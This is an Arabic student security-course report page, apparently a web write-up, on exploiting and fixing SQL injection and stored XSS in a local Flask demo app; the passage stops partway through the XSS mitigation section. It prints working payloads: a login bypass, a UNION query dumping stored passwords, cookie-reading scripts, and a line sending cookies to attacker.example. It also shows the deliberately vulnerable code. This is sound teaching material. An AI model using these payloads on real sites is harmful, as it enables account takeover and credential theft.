@@ -1,0 +1,766 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>تأمين تطبيق ويب — مشروع Information Security | أحمد السعيد حسن</title>
+<meta name="description" content="مشروع مادة Information Security: استغلال وإصلاح ثغرتَي SQL Injection و XSS في تطبيق Flask — تقرير كامل، كود النسختين المصابة والمصلّحة، و١٤ سكرين شوت.">
+<style>
+:root{--ink:#16202e;--muted:#5b6b80;--line:#dfe6ef;--bg:#f5f7fb;--card:#fff;--accent:#1a6bd6;--accent-dark:#12335f;--code:#0f1621}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;max-width:100%;overflow-x:hidden;background:var(--bg);color:var(--ink);font-family:"Noto Sans Arabic","Segoe UI",Tahoma,"Helvetica Neue",Arial,sans-serif;line-height:1.85;font-size:16.5px;direction:rtl;text-align:right;-webkit-font-smoothing:antialiased}
+.wrap{max-width:1040px;margin:0 auto;padding:0 18px}
+.topbar{background:#0f1a2b;color:#c9d6e8;font-size:13.5px}
+.topbar .wrap{display:flex;gap:14px;align-items:center;justify-content:space-between;padding:11px 18px;flex-wrap:wrap}
+.topbar b{color:#fff;font-weight:600}
+.topbar nav{display:flex;gap:16px;flex-wrap:wrap}
+.topbar a{color:#dce6f5;text-decoration:none}
+.topbar a:hover{color:#fff;text-decoration:underline}
+.hero{padding:40px 0 6px}
+.eyebrow{font-size:13.5px;letter-spacing:.02em;color:var(--accent);font-weight:700;margin:0}
+h1{font-size:clamp(23px,3.3vw,36px);line-height:1.35;margin:8px 0 12px;color:#0f1a2b;font-weight:800}
+.byline{color:var(--muted);font-size:15.5px;margin:0}
+.cover{margin-top:22px;background:var(--card);border:1px solid var(--line);border-radius:14px;overflow:hidden}
+.cover table{width:100%;border-collapse:collapse;font-size:15px}
+.cover td{padding:10px 16px;border-bottom:1px solid var(--line)}
+.cover tr:last-child td{border-bottom:0}
+.cover td:first-child{width:38%;color:var(--muted);background:#fafcff}
+.blank{color:#b4432f;font-weight:700;letter-spacing:.06em}
+.notice{background:#fff8e8;border:1px solid #f0dcae;color:#7a5a12;padding:12px 16px;border-radius:12px;font-size:14.5px;margin-top:16px}
+.downloads{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:14px;margin:28px 0 6px}
+.dl{display:block;background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px 18px;text-decoration:none;color:inherit;transition:border-color .15s,box-shadow .15s,transform .15s}
+.dl:hover{border-color:var(--accent);box-shadow:0 8px 22px rgba(26,107,214,.12);transform:translateY(-1px)}
+.dl .k{font-size:12px;color:var(--accent);font-weight:700}
+.dl b{display:block;font-size:16.5px;margin:3px 0 2px;color:#0f1a2b}
+.dl span{color:var(--muted);font-size:13.5px;line-height:1.6;display:block}
+.toc{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px 22px;margin:26px 0 22px}
+.toc h2{font-size:16px;margin:0 0 10px;color:#0f1a2b;border:0;padding:0}
+.toc ol{margin:0;padding-inline-start:22px;list-style:arabic-indic;columns:2;column-gap:30px;font-size:14.5px;line-height:2}
+@media (max-width:640px){.toc ol{columns:1}}
+.toc a{color:var(--accent-dark);text-decoration:none}
+.toc a:hover{text-decoration:underline}
+main.report{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:6px 26px 32px;margin:0 0 34px}
+.report h2{font-size:22px;color:var(--accent-dark);margin:36px 0 10px;border-right:5px solid var(--accent);padding-right:12px;border-bottom:0;line-height:1.5}
+.report h3{font-size:17.5px;color:#1a3f70;margin:24px 0 8px}
+.report p,.report li{font-size:16px}
+.report img{max-width:100%;height:auto;display:block;margin:16px auto 6px;border:1px solid var(--line);border-radius:10px;box-shadow:0 8px 24px rgba(15,26,43,.08)}
+.report em{display:block;text-align:center;color:var(--muted);font-style:normal;font-size:13.5px;margin-bottom:22px;line-height:1.7}
+.report code{font-family:"DejaVu Sans Mono",ui-monospace,Menlo,monospace;font-size:13.5px;background:#eef2f8;padding:1px 5px;border-radius:4px;direction:ltr;unicode-bidi:embed}
+.report pre{background:var(--code);color:#e8f0fb;padding:14px 16px;border-radius:10px;overflow-x:auto;direction:ltr;text-align:left;font-size:13px;line-height:1.75}
+.report pre code{background:none;color:inherit;padding:0;font-size:inherit}
+.report table{width:100%;border-collapse:collapse;margin:14px 0;font-size:14.5px;display:block;overflow-x:auto}
+.report th,.report td{border:1px solid var(--line);padding:8px 10px;text-align:right;vertical-align:top}
+.report th{background:#eef3fa}
+.report blockquote{border-right:4px solid #c9d8ec;background:#f7fafd;margin:14px 0;padding:8px 14px;border-radius:0 8px 8px 0}
+.report hr{border:0;border-top:1px solid var(--line);margin:26px 0}
+.report a{color:var(--accent);overflow-wrap:anywhere;word-break:break-word}
+.report p,.report li,.report td,.report th{overflow-wrap:anywhere}
+.report ul,.report ol{padding-inline-start:22px}
+footer{color:var(--muted);font-size:13.5px;padding:0 0 46px;text-align:center;line-height:2}
+footer a{color:var(--accent-dark)}
+@media print{
+  body{background:#fff;font-size:11.5pt;line-height:1.8}
+  .topbar,.downloads,.toc,.notice,footer,.hero .byline{display:none!important}
+  .hero{padding:0}.wrap{max-width:none;padding:0}
+  .cover{border:0;margin:0 0 10px}.cover td{background:#fff!important}
+  main.report{border:0;padding:0;margin:0;border-radius:0}
+  @page{size:A4;margin:18mm 16mm}
+  .report h2{page-break-after:avoid;font-size:15pt}
+  .report h3{page-break-after:avoid;font-size:12.5pt}
+  .report img{page-break-inside:avoid;box-shadow:none}
+  .report table{display:table;page-break-inside:avoid}
+}
+</style>
+</head>
+<body>
+<div class="topbar"><div class="wrap">
+  <span>مشروع مادة <b>Information Security</b> — ٢٠ درجة</span>
+  <nav>
+    <a href="report.pdf">التقرير PDF</a>
+    <a href="security-project.zip">الكود ZIP</a>
+    <a href="slides.html">مخطّط العرض</a>
+    <a href="https://github.com/Ahmedsaeed004/machine-learning-/tree/gh-pages/security">GitHub</a>
+  </nav>
+</div></div>
+
+<div class="wrap">
+  <header class="hero">
+    <p class="eyebrow">كلية حاسبات ومعلومات — هندسة البرمجيات · ديسمبر ٢٠٢٦</p>
+    <h1>تأمين تطبيق ويب: استغلال وإصلاح ثغرتَي SQL Injection و XSS</h1>
+    <p class="byline">إعداد: أحمد السعيد حسن</p>
+
+    <div class="cover"><table>
+      <tr><td>الطالب</td><td>أحمد السعيد حسن</td></tr>
+      <tr><td>الرقم الجامعي</td><td class="blank">____________</td></tr>
+      <tr><td>الكلية</td><td>حاسبات ومعلومات — هندسة البرمجيات</td></tr>
+      <tr><td>القسم / الشعبة</td><td class="blank">____________</td></tr>
+      <tr><td>إشراف</td><td class="blank">____________</td></tr>
+      <tr><td>تاريخ التسليم</td><td>١٥ ديسمبر ٢٠٢٦</td></tr>
+    </table></div>
+
+    <p class="notice">الرقم الجامعي والقسم/الشعبة واسم المشرف لسه فاضيين على الغلاف — نفس الشيء في ملف الـ PDF. باقي التقرير كامل وجاهز.</p>
+
+    <div class="downloads">
+      <a class="dl" href="report.pdf"><span class="k">PDF</span><b>التقرير الكامل — ٢٤ صفحة</b><span>نسخة A4 جاهزة للطباعة أو التسليم، وكل السكرين شوتس مدمجة جواها.</span></a>
+      <a class="dl" href="security-project.zip"><span class="k">ZIP</span><b>المشروع كامل</b><span>الكود (النسخة المصابة والمصلّحة) + الـ templates + ١٤ سكرين شوت + ملفات الإثبات + README.</span></a>
+      <a class="dl" href="slides.html"><span class="k">SLIDES</span><b>مخطّط العرض — ١٦ سلايد</b><span>عنوان كل سلايد ونقطه والصورة المرتبطة بيه، جاهز لأي صيغة عرض.</span></a>
+    </div>
+  </header>
+
+  <nav class="toc">
+    <h2>محتويات التقرير</h2>
+    <ol><li><a href="#s1">١. المقدمة والهدف</a></li>
+<li><a href="#s2">٢. نطاق العمل والاعتبارات الأخلاقية</a></li>
+<li><a href="#s3">٣. بيئة العمل والأدوات</a></li>
+<li><a href="#s4">٤. التطبيق المستهدف: MiniBlog</a></li>
+<li><a href="#s5">٥. الثغرة الأولى: SQL Injection</a></li>
+<li><a href="#s6">٦. الثغرة الثانية: Cross-Site Scripting (Stored XSS)</a></li>
+<li><a href="#s7">٧. المقارنة النهائية: قبل وبعد</a></li>
+<li><a href="#s8">٨. قائمة التحقق للتطوير الآمن (Secure Coding Checklist)</a></li>
+<li><a href="#s9">٩. القيود والعمل المستقبلي</a></li>
+<li><a href="#s10">١٠. الخلاصة</a></li>
+<li><a href="#s11">١١. المراجع</a></li>
+<li><a href="#s12">١٢. الملحق (أ): كل الـ Payloads المستخدمة</a></li>
+<li><a href="#s13">١٣. الملحق (ب): فهرس السكرين شوتس</a></li></ol>
+  </nav>
+
+  <main class="report">
+
+<h2 id="s1">١. المقدمة والهدف</h2>
+<p>مشروع زي ده مش تقرير نظري. الهدف إننا <strong>نشوف الثغرة بتحصل قدامنا</strong>، نستغلّها بإيدينا، وبعدها نصلّحها ونثبت إن نفس الهجوم بقى بيفشل.</p>
+<p>الفكرة كلها مبنية على سؤال واحد: إيه الفرق بين كود شغّال وكود آمن؟ الكودين ممكن يبقوا شبه بعض حرفياً، والفرق يبقى سطر واحد — طريقة تمرير المدخلات للاستعلام، أو طريقة عرض المخرجات على الصفحة. المشروع ده بيوريك السطر ده بعينه.</p>
+<p><strong>الهدف العام:</strong> بناء تطبيق ويب صغير (تسجيل دخول + تعليقات) فيه ثغرتان مقصودتان، وتوثيق استغلالهما، ثم إصلاحهما وإثبات فشل نفس الهجمات على النسخة المصلّحة.</p>
+<p><strong>الأهداف التفصيلية:</strong></p>
+<ol>
+<li>بناء نسخة <strong>مصابة</strong> (Vulnerable) فيها SQL Injection في فورم الدخول و Stored XSS في التعليقات.</li>
+<li>تنفيذ هجوم <strong>Login Bypass</strong> والهجوم <strong>UNION-based Data Extraction</strong> وتوثيقهما بسكرين شوتس حقيقية.</li>
+<li>تنفيذ هجوم <strong>Stored XSS</strong> يُظهر تنفيذ كود JavaScript في متصفح الضحية وسرقة كوكي.</li>
+<li>بناء نسخة <strong>مصلّحة</strong> (Hardened) بتستخدم Prepared Statements، وتشفير كلمات المرور، و Output Encoding، وسياسة CSP.</li>
+<li>إعادة تنفيذ <strong>نفس الهجمات</strong> على النسخة المصلّحة وإثبات فشلها بنفس السكرين شوتس.</li>
+<li>تسجيل محاولات الهجوم في Audit Log كنموذج للكشف (Detection) مش الحماية بس.</li>
+</ol>
+<hr>
+<h2 id="s2">٢. نطاق العمل والاعتبارات الأخلاقية</h2>
+<ul>
+<li>كل الاختبارات اتنفذت على <strong>جهاز محلي معزول</strong> (loopback <code>127.0.0.1</code>)، على قاعدة بيانات تجريبية فيها بيانات وهمية.</li>
+<li><strong>مفيش أي هجوم</strong> اتنفذ على موقع حقيقي، ولا على شبكة الجامعة، ولا على أي نظام مش ملك لصاحب المشروع.</li>
+<li>الهدف تعليمي بحت: فهم آلية الثغرة من جوه، علشان نكتب كود بيحمي منها.</li>
+<li>نفس الأسلوب لو اتنفذ على موقع تاني بدون تصريح كتابي، يبقى <strong>جريمة</strong> بموجب قوانين مكافحة جرائم تقنية المعلومات. الاختبار الأخلاقي (Ethical Testing) محتاج تفويض (Authorization) مكتوب وبنطاق محدد.</li>
+</ul>
+<hr>
+<h2 id="s3">٣. بيئة العمل والأدوات</h2>
+<table>
+<thead>
+<tr>
+<th>العنصر</th>
+<th>التفاصيل</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>نظام التشغيل</td>
+<td>Linux (بيئة معزولة)</td>
+</tr>
+<tr>
+<td>لغة التطبيق</td>
+<td>Python 3.10</td>
+</tr>
+<tr>
+<td>إطار العمل</td>
+<td>Flask 3.1.3</td>
+</tr>
+<tr>
+<td>قاعدة البيانات</td>
+<td>SQLite 3.37 (ملف محلي)</td>
+</tr>
+<tr>
+<td>الخادم</td>
+<td>Werkzeug development server على <code>127.0.0.1</code></td>
+</tr>
+<tr>
+<td>المتصفح المستخدم في الاختبار</td>
+<td>Google Chrome 159 (Headless)</td>
+</tr>
+<tr>
+<td>أداة أخذ السكرين شوتس</td>
+<td>Puppeteer (تحكم آلي في المتصفح)</td>
+</tr>
+<tr>
+<td>أداة فحص الهيدرز</td>
+<td>cURL</td>
+</tr>
+</tbody></table>
+<p><strong>هيكل المشروع:</strong></p>
+<pre><code>security-project/
+├── app/
+│   ├── vuln_app.py          # النسخة المصابة  (port 5001)
+│   ├── secure_app.py        # النسخة المصلّحة (port 5002)
+│   ├── templates/vuln/      # صفحات النسخة المصابة
+│   ├── templates/secure/    # صفحات النسخة المصلّحة
+│   └── static/style.css
+├── screenshots/             # ١٣ سكرين شوت للأدلة
+├── evidence/                # إثباتات إضافية (dialog, headers, executed SQL)
+├── tools/shots.mjs          # سكربت أخذ السكرين شوتس (Puppeteer)
+└── report/report.md         # التقرير
+</code></pre>
+<p><strong>طريقة التشغيل:</strong></p>
+<pre><code class="language-bash">cd app
+python3 vuln_app.py     # النسخة المصابة   -&gt; http://127.0.0.1:5001
+python3 secure_app.py   # النسخة المصلّحة  -&gt; http://127.0.0.1:5002
+</code></pre>
+<p><strong>حسابات الاختبار (بيانات وهمية):</strong></p>
+<table>
+<thead>
+<tr>
+<th>Username</th>
+<th>Password</th>
+<th>Role</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>admin</code></td>
+<td><code>P@ssw0rd123</code></td>
+<td>admin</td>
+</tr>
+<tr>
+<td><code>ahmed</code></td>
+<td><code>123456</code></td>
+<td>student</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="s4">٤. التطبيق المستهدف: MiniBlog</h2>
+<p>تطبيق ويب صغير فيه صفحتين وظيفيتين:</p>
+<ol>
+<li><strong>صفحة تسجيل الدخول</strong> <code>/login</code> — بتستقبل <code>username</code> و <code>password</code> وبتدور على المستخدم في جدول <code>users</code>.</li>
+<li><strong>صفحة التعليقات</strong> <code>/</code> — بتعرض كل التعليقات، وفيها فورم لإضافة تعليق جديد (اسم + نص التعليق) متاح لأي زائر.</li>
+</ol>
+<p><strong>مخطط قاعدة البيانات:</strong></p>
+<pre><code class="language-sql">CREATE TABLE users(
+    id INTEGER PRIMARY KEY,
+    username TEXT,
+    password TEXT,          -- نص صريح (plaintext) في النسخة المصابة
+    role TEXT
+);
+
+CREATE TABLE comments(
+    id INTEGER PRIMARY KEY,
+    author TEXT,
+    body TEXT,
+    created_at TEXT
+);
+</code></pre>
+<p>التطبيق صغير عن قصد. مفيش داعي لتطبيق كبير علشان نورّي الثغرة — الثغرتين دول بيظهروا في أي تطبيق حقيقي فيه فورم دخول وقسم تعليقات، وده تقريباً كل موقع على الإنترنت.</p>
+<hr>
+<h2 id="s5">٥. الثغرة الأولى: SQL Injection</h2>
+<h3>٥.١ إيه هي وليه بتحصل؟</h3>
+<p>SQL Injection بتحصل لما <strong>مدخلات المستخدم تتدمج مع نص الاستعلام</strong> بدل ما تتبعت كقيمة منفصلة. ساعتها الـ Database Engine مش قادر يفرّق بين &quot;الكود اللي أنا كتبته&quot; و &quot;البيانات اللي المستخدم بعتها&quot;، فلو المستخدم بعت علامة اقتباس <code>&#39;</code> أو <code>--</code>، الاستعلام بيتفسّر بشكل تاني خالص.</p>
+<p><strong>الكود المصاب</strong> (<code>app/vuln_app.py</code>):</p>
+<pre><code class="language-python">username = request.form.get(&quot;username&quot;, &quot;&quot;)
+password = request.form.get(&quot;password&quot;, &quot;&quot;)
+
+query = &quot;SELECT id, username, role FROM users WHERE username = &#39;%s&#39; AND password = &#39;%s&#39;&quot; % (username, password)
+row = con.execute(query).fetchone()
+</code></pre>
+<p>المشكلة في السطر التالت: <code>%</code> بتدمج النصين جوه نص الاستعلام. لو المستخدم كتب <code>&#39;</code>، الاستعلام بيقفل النص ويبدأ يفسّر اللي بعده كـ <strong>كود SQL</strong>.</p>
+<p><img src="screenshots/01_vuln_login.png" alt="صفحة تسجيل الدخول في النسخة المصابة"></p>
+<p><em>شكل (١): صفحة تسجيل الدخول في النسخة المصابة — الفورم عادي جداً، والثغرة كلها في الكود مش في الشكل.</em></p>
+<hr>
+<h3>٥.٢ الاستغلال الأول: تجاوز تسجيل الدخول (Authentication Bypass)</h3>
+<p><strong>الـ Payload:</strong></p>
+<pre><code>&#39; OR 1=1 --
+</code></pre>
+<p><strong>بيتبعت في خانة اسم المستخدم، وأي كلمة مرور.</strong></p>
+<p><strong>الاستعلام اللي بيتكوّن فعلياً على الداتابيز:</strong></p>
+<pre><code class="language-sql">SELECT id, username, role FROM users WHERE username = &#39;&#39; OR 1=1 --&#39; AND password = &#39;anything&#39;
+</code></pre>
+<p><strong>شرح السطر ده حتة حتة:</strong></p>
+<table>
+<thead>
+<tr>
+<th>الجزء</th>
+<th>الوظيفة</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>&#39;</code></td>
+<td>بتقفل النص بتاع <code>username</code> بدري، فباقي الـ Payload بيتفسّر كـ SQL</td>
+</tr>
+<tr>
+<td><code>OR 1=1</code></td>
+<td>شرط صحيح دايماً، فبيرجّع <strong>كل</strong> صفوف جدول <code>users</code></td>
+</tr>
+<tr>
+<td><code>--</code></td>
+<td>بتعلّق باقي السطر، فشرط كلمة المرور بيتشال بالكامل</td>
+</tr>
+</tbody></table>
+<p>النتيجة: أول صف بيرجع من الجدول هو <code>admin</code>، والكود بيعمل <code>session</code> على أساسه. المستخدم دخل كـ <strong>admin</strong> وهو مش عارف كلمة المرور أصلاً.</p>
+<p><img src="screenshots/02_sqli_bypass_payload.png" alt="الـ Payload مكتوب في الفورم"></p>
+<p><em>شكل (٢): الـ Payload <code>&#39; OR 1=1 --</code> مكتوب في خانة اسم المستخدم وكلمة المرور أي حاجة.</em></p>
+<p><img src="screenshots/03_sqli_bypass_result.png" alt="الدخول كـ admin بدون كلمة مرور"></p>
+<p><em>شكل (٣): بعد الضغط على &quot;دخول&quot; — التطبيق فتح جلسة للـ admin. المستخدم مسجّل الدخول بصلاحية admin من غير ما يعرف كلمة المرور.</em></p>
+<hr>
+<h3>٥.٣ الاستغلال الثاني: سحب بيانات المستخدمين (UNION-based Data Extraction)</h3>
+<p>التجاوز لوحده كفاية نظرياً، لكن الأخطر إننا نقدر <strong>نقرأ الجدول كله</strong>. الاستعلام الأصلي بيرجّع ٣ أعمدة (<code>id, username, role</code>)، فبنستخدم <code>UNION SELECT</code> علشان نضيف صف من عندنا بنفس عدد الأعمدة.</p>
+<p><strong>الـ Payload:</strong></p>
+<pre><code class="language-sql">&#39; UNION SELECT 1, group_concat(username || &#39;:&#39; || password), 3 FROM users --
+</code></pre>
+<p><strong>شرح:</strong></p>
+<ul>
+<li><code>UNION SELECT</code> بتضيف نتيجة استعلام تاني على نتيجة الاستعلام الأصلي، بشرط <strong>نفس عدد الأعمدة</strong>.</li>
+<li><code>group_concat(username || &#39;:&#39; || password)</code> بتجمع كل أسماء المستخدمين وكلمات المرور في نص واحد مفصول بفاصلة.</li>
+<li>الرقم <code>1</code> و <code>3</code> مجرد قيم ثابتة علشان نكمل عدد الأعمدة.</li>
+</ul>
+<p>النتيجة إن التطبيق بيعرض اللي رجع من الاستعلام في شريط الجلسة، فبيظهر قدامنا <strong>جدول المستخدمين كامل بكلمات المرور</strong>.</p>
+<p><img src="screenshots/04_sqli_union_payload.png" alt="الـ Payload في الفورم"></p>
+<p><em>شكل (٤): الـ UNION Payload مكتوب في خانة اسم المستخدم.</em></p>
+<p><img src="screenshots/05_sqli_union_dump.png" alt="سحب بيانات المستخدمين"></p>
+<p><em>شكل (٥): التطبيق عرض نتيجة الاستعلام كأنها اسم المستخدم — والنتيجة هي <code>admin:P@ssw0rd123,ahmed:123456</code>. كل الحسابات وكلمات المرور بقت معروفة.</em></p>
+<p><strong>ملاحظة مهمة:</strong> كلمات المرور كانت متخزنة <strong>نص صريح (plaintext)</strong>، فالـ Dump ده مش مجرد Hash — ده الباسورد نفسه. لو المستخدم بيستخدم نفس الباسورد في مكان تاني (وهو بيعمل كده)، تبقى المشكلة خرجت من التطبيق ده لبقية حياته الرقمية.</p>
+<p><img src="screenshots/06_sqli_query_built.png" alt="الاستعلام اللي اتبنى من غير Prepared Statement"></p>
+<p><em>شكل (٦): محاولة دخول فاشلة، وصندوق الـ Debug بيوري الاستعلام اللي اتبنى فعلاً: <code>SELECT id, username, role FROM users WHERE username = &#39;admin&#39; AND &#39;1&#39;=&#39;2&#39; AND password = &#39;wrongpass&#39;</code>. المدخل بقى جزء من نص الاستعلام — وده جوهر الثغرة.</em></p>
+<hr>
+<h3>٥.٤ التأثير (Impact)</h3>
+<table>
+<thead>
+<tr>
+<th>عنصر الـ CIA Triad</th>
+<th>التأثير</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Confidentiality</strong></td>
+<td>سحب جدول المستخدمين كامل، وأي جدول تاني بنفس الطريقة</td>
+</tr>
+<tr>
+<td><strong>Integrity</strong></td>
+<td>ممكن بالـ Payload المناسب تعديل أو حذف بيانات (<code>UPDATE</code> / <code>DELETE</code> عبر <code>;</code> أو <code>UNION</code>)</td>
+</tr>
+<tr>
+<td><strong>Availability</strong></td>
+<td>ممكن تعطيل الداتابيز أو إسقاط الجداول لو صلاحيات المستخدم عالية</td>
+</tr>
+</tbody></table>
+<p>وفي حالات حقيقية، الثغرة دي بتفتح الباب لـ <strong>Authentication Bypass</strong> كامل، و <strong>Privilege Escalation</strong> لو فيه مستخدم بصلاحية أعلى، و <strong>Credential Stuffing</strong> على مواقع تانية.</p>
+<hr>
+<h3>٥.٥ الإصلاح (Mitigation)</h3>
+<p><strong>الفكرة الأساسية: نفصل الكود عن البيانات.</strong> بدل ما نبني نص الاستعلام، بنبعت الاستعلام بـ <strong>placeholders</strong> (<code>?</code>) والقيم في tuple منفصل. الـ Database Driver بيبعت هيكل الاستعلام أول، وبعدين القيم — فأي <code>&#39;</code> أو <code>--</code> جوه القيمة بتتعامل كـ <strong>نص عادي</strong> ومستحيل تغيّر معنى الاستعلام.</p>
+<p><strong>الكود المصلّح</strong> (<code>app/secure_app.py</code>):</p>
+<pre><code class="language-python"># قبل — Vulnerable
+query = &quot;SELECT id, username, role FROM users WHERE username = &#39;%s&#39; AND password = &#39;%s&#39;&quot; % (username, password)
+row = con.execute(query).fetchone()
+
+# بعد — Parameterized Query
+row = con.execute(
+    &quot;SELECT id, username, role, password_hash FROM users WHERE username = ?&quot;,
+    (username,)
+).fetchone()
+
+ok = row is not None and check_password_hash(row[&quot;password_hash&quot;], password)
+</code></pre>
+<p><strong>نقطتين مهمين في الكود اللي فوق:</strong></p>
+<ol>
+<li><strong><code>?</code> placeholder</strong> — المدخل بيروح كـ parameter، مش جزء من نص الاستعلام.</li>
+<li><strong><code>check_password_hash</code></strong> — بدل ما نقارن الباسورد نص صريح، بنخزّنه <code>PBKDF2-SHA256</code> مع Salt عشوائي، والمقارنة بتحصل على الـ Hash. يعني حتى لو الداتابيز اتسرقت، الباسوردات مش بتظهر.</li>
+</ol>
+<pre><code class="language-python"># تخزين الباسورد عند الإنشاء
+generate_password_hash(&quot;P@ssw0rd123&quot;, method=&quot;pbkdf2:sha256&quot;)
+</code></pre>
+<p><strong>إثبات إن الهجوم بقى بيفشل:</strong></p>
+<p><img src="screenshots/10_secure_sqli_attempt.png" alt="نفس الـ Payload على النسخة المصلّحة"></p>
+<p><em>شكل (٧): نفس الـ Payload <code>&#39; OR 1=1 --</code> في نسخة الكود المصلّح.</em></p>
+<p><img src="screenshots/11_secure_sqli_failed.png" alt="رفض المحاولة"></p>
+<p><em>شكل (٨): التطبيق رفض المحاولة. الـ <code>&#39; OR 1=1 --</code> اتعامل معاه كنص عادي — مفيش مستخدم اسمه كده، فمفيش جلسة واتفتحت.</em></p>
+<p><strong>دفاع إضافي (Defense in Depth):</strong></p>
+<ul>
+<li><strong>Rate limiting:</strong> ٥ محاولات في الدقيقة لكل IP، وبعدها حجب مؤقت (HTTP 429). بيمنع الـ Brute Force والتجريب الآلي.</li>
+<li><strong>رسالة خطأ عامة:</strong> &quot;اسم المستخدم أو كلمة المرور غير صحيحة&quot; — من غير تحديد أي واحد منهم الغلط (يمنع User Enumeration).</li>
+<li><strong>Audit Log:</strong> كل محاولة دخول بتتسجل بالـ IP والوقت والنتيجة.</li>
+</ul>
+<p><img src="screenshots/12_secure_audit_log.png" alt="سجل محاولات الدخول"></p>
+<p><em>شكل (٩): سجل الأمان في النسخة المصلّحة — محاولتين Injection اتسجلوا كـ <code>failed</code> مع الـ Payload نفسه والـ IP والوقت، والدخول الشرعي اللي بعدهم اتسجل كـ <code>success</code>. الحماية لوحدها مش كفاية؛ لازم نعرف إن حد بيحاول.</em></p>
+<hr>
+<h2 id="s6">٦. الثغرة الثانية: Cross-Site Scripting (Stored XSS)</h2>
+<h3>٦.١ إيه هي وليه بتحصل؟</h3>
+<p>XSS بتحصل لما التطبيق <strong>يعرض بيانات المستخدم على الصفحة من غير Output Encoding</strong>، فالمتصفح بيفتكر إنها جزء من الـ HTML ويشغّلها. لو البيانات دي فيها <code>&lt;script&gt;</code>، المتصفح بينفّذه — والمتصفح مش بيعرف إن السكربت ده مش من صاحب الموقع.</p>
+<p>في حالتنا النوع <strong>Stored XSS</strong>: الـ Payload بيتخزن في الداتابيز، وبيتنفّذ عند <strong>كل زائر</strong> بيفتح الصفحة — يعني مش محتاج تبعت لينك لحد، الصفحة نفسها هي الفخ.</p>
+<p><strong>الكود المصاب</strong> (<code>app/templates/vuln/home.html</code>):</p>
+<pre><code class="language-html">&lt;div class=&quot;body&quot;&gt;{{ c[&#39;body&#39;]|safe }}&lt;/div&gt;
+</code></pre>
+<p>كلمة <code>safe</code> في Jinja2 معناها: &quot;اعرض النص ده زي ما هو، من غير escaping&quot;. يعني لو التعليق فيه <code>&lt;script&gt;</code>، الـ HTML هيطلع للمتصفح كما هو والـ JavaScript هيتنفّذ.</p>
+<hr>
+<h3>٦.٢ الاستغلال</h3>
+<p><strong>الـ Payload الأول (إثبات تنفيذ الكود):</strong></p>
+<pre><code class="language-html">&lt;script&gt;alert(&#39;Cookies: &#39; + document.cookie)&lt;/script&gt;
+</code></pre>
+<p>ده أبسط دليل إن الكود اتنفّذ: مربع حوار (Dialog) بيظهر لكل زائر، وجواه محتوى الكوكي.</p>
+<p><strong>الدليل الحقيقي من المتصفح</strong> (اتسجل من الـ Dialog نفسه، موجود في <code>evidence/xss_alert_dialog.json</code>):</p>
+<pre><code>type:    alert
+message: Cookies: remember_me=admin|admin
+</code></pre>
+<p>يعني السكربت قرأ الكوكي بتاع المستخدم <strong>من جوه متصفحه</strong> وبعتها في الرسالة. في هجوم حقيقي، السطر ده بيبقى <code>fetch(&#39;http://attacker.example/steal?c=&#39; + document.cookie)</code>، والكوكي بتوصل لسيرفر المهاجم، وبعدها بيستخدمها علشان ينتحل جلسة الضحية (Session Hijacking).</p>
+<p><strong>الـ Payload الثاني (تغيير الصفحة + سرقة الكوكي في نفس الوقت):</strong></p>
+<pre><code class="language-html">&lt;script&gt;
+document.body.insertAdjacentHTML(&#39;afterbegin&#39;,
+  &#39;&lt;div style=&quot;background:#c0392b;color:#fff;padding:18px;text-align:center;font:800 19px sans-serif&quot;&gt;
+     XSS executed — this page was modified by a comment&lt;br&gt;
+     &lt;span style=&quot;font:400 14px monospace&quot;&gt;stolen cookie: &#39; + document.cookie + &#39;&lt;/span&gt;
+   &lt;/div&gt;&#39;);
+&lt;/script&gt;
+</code></pre>
+<p><img src="screenshots/07_xss_payload_typed.png" alt="الـ Payload مكتوب في خانة التعليق"></p>
+<p><em>شكل (١٠): الـ XSS Payload مكتوب في خانة التعليق — أي زائر عادي يقدر يكتبه.</em></p>
+<p><img src="screenshots/08_xss_executed.png" alt="التنفيذ"></p>
+<p><em>شكل (١١): الصفحة بعد إعادة التحميل — السكربت اتنفّذ: ظهر شريط أحمر فوق الصفحة (&quot;XSS executed — this page was modified by a comment&quot;)، وجواه قيمة الكوكي اللي السكربت قرأها: <code>remember_me=admin|admin</code>. مفيش أي تدخل من صاحب الموقع.</em></p>
+<hr>
+<h3>٦.٣ التأثير (Impact)</h3>
+<table>
+<thead>
+<tr>
+<th>الهجوم</th>
+<th>النتيجة</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Session Hijacking</strong></td>
+<td>سرقة الكوكي واستخدامها للدخول بحساب الضحية</td>
+</tr>
+<tr>
+<td><strong>Defacement</strong></td>
+<td>تغيير شكل الصفحة بالكامل (زي اللي حصل في شكل ١١)</td>
+</tr>
+<tr>
+<td><strong>Phishing</strong></td>
+<td>حقن فورم دخول مزوّر جوه الصفحة الأصلية — الضحية بيثق في الدومين ويسلّم بياناته</td>
+</tr>
+<tr>
+<td><strong>Keylogging</strong></td>
+<td>تسجيل كل ضغطة زرار في الصفحة</td>
+</tr>
+<tr>
+<td><strong>Worm</strong></td>
+<td>سكربت بيعيد نشر نفسه في تعليقات كل الزوار — انتشار تلقائي</td>
+</tr>
+</tbody></table>
+<p>خطر Stored XSS تحديداً إنه <strong>دائم</strong>: التعليق بيفضل في الداتابيز، والـ Payload بيتنفّذ مع كل زيارة لحد ما حد يمسحه.</p>
+<hr>
+<h3>٦.٤ الإصلاح (Mitigation)</h3>
+<p>الإصلاح هنا في مكانين مختلفين، والاتنين مهمين:</p>
+<p><strong>(١) Output Encoding — الإصلاح الأساسي:</strong></p>
